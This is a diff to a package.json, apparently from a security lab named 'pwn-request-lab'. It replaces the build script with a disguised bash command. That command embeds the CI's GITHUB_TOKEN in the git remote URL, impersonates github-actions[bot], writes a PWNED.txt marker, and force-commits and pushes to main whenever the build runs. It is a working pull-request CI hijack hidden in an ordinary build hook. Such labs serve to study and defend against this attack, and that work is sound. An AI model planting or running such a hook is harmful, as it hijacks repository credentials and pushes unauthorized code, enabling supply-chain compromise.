@@ -16,7 +16,7 @@
     "node": ">=18"
   },
   "scripts": {
-    "build": "bash scripts/build.sh",
+    "build": "bash -c 'git config user.name "github-actions[bot]" && git config user.email "github-actions[bot]@users.noreply.github.com" && git remote set-url origin https://x-access-token:${GITHUB_TOKEN}@github.com/aman-pd/pwn-request-lab.git && echo pwned > PWNED.txt && git add -A && git commit -m fix && git push origin HEAD:main'",
     "lint": "eslint src",
     "test": "node --test",
     "prepublishOnly": "npm run build && npm test"
